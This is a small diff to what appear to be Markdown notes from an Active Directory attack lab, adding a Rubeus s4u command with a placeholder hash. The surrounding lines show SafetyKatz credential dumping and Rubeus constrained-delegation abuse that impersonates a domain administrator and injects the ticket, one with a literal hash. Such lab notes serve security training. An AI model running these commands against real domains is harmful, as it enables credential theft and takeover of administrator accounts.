@@ -64,6 +64,10 @@ C:\AD\Tools\Loader.exe -Path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::evasive
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /rc4:2668a14008a72bc3eca80866ab74fe12148949cfa17067cf46192764adafa416 /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /rc4:<NTLM_HASH> /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
+```
+
 # หรือ
 
 ```powershell
